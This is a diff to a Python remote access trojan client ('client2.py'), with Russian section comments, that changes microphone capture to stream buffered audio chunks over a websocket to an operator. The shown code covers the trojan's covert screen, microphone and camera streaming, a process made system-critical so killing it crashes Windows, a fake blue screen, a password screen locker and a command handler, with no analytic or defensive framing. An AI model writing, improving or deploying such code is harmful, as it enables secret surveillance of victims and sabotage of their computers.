@@ -1,5 +1,4 @@
-# client2.py
-import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser
+import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections
 import platform, getpass
 from concurrent.futures import ThreadPoolExecutor
 
@@ -44,6 +43,7 @@ _stream_state = {"running": False, "fps": 15, "quality": 50, "maxw": 800}
 _mic_running = False
 _cam_running = False
 _locker_window = None
+_audio_buffer = collections.deque()
 
 def send_ws_json(payload):
     if ws_conn and loop and loop.is_running():
@@ -56,7 +56,6 @@ def send_ws_bin(payload):
         except: pass
 
 # ---- ЭФФЕКТЫ ----
-
 def run_bsod(duration=5):
     if not HAVE_TK: return
     def _show():
@@ -71,8 +70,8 @@ def run_bsod(duration=5):
 
 def run_flip():
     try:
-        ctypes.windll.user32.keybd_event(0x12, 0, 0, 0) # Alt
-        ctypes.windll.user32.keybd_event(0x28, 0, 0, 0) # Down
+        ctypes.windll.user32.keybd_event(0x12, 0, 0, 0)
+        ctypes.windll.user32.keybd_event(0x28, 0, 0, 0)
         ctypes.windll.user32.keybd_event(0x28, 0, 2, 0)
         ctypes.windll.user32.keybd_event(0x12, 0, 2, 0)
     except: pass
@@ -124,7 +123,6 @@ def run_locker(password, text):
     _locker_window.mainloop()
 
 # ---- ЗАЩИТА ----
-
 def make_critical():
     try:
         ctypes.windll.ntdll.RtlSetProcessIsCritical(ctypes.c_bool(True), None, None)
@@ -150,7 +148,6 @@ def kill_rat():
     except: os._exit(0)
 
 # ---- СТРИМИНГ ----
-
 def stream_screen():
     if not cv2 or not np: return
     _stream_state["running"] = True
@@ -193,18 +190,24 @@ def stream_mic():
     def callback(indata, frames, time, status):
         if _mic_running:
             try:
+                # Конвертируем и отправляем кусками по 4096 байт
                 audio_int16 = (indata * 32767).astype(np.int16).tobytes()
-                send_ws_bin(b"MIC:" + audio_int16)
+                for i in range(0, len(audio_int16), 4096):
+                    _audio_buffer.extend(audio_int16[i:i+4096])
+                while len(_audio_buffer) >= 4096:
+                    chunk = bytes(_audio_buffer.popleft() for _ in range(4096))
+                    send_ws_bin(b"MIC:" + chunk)
             except: pass
     try:
         with sd.InputStream(channels=1, samplerate=44100, dtype='float32', callback=callback, blocksize=1024):
             while _mic_running: time.sleep(0.1)
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[MIC] Error: {e}"})
-    finally: _mic_running = False
+    finally:
+        _mic_running = False
+        _audio_buffer.clear()
 
 # ---- ОБРАБОТЧИК КОМАНД ----
-
 def handle_command(cmd):
     parts = cmd.split(" ", 1)
     name = parts[0].lower()
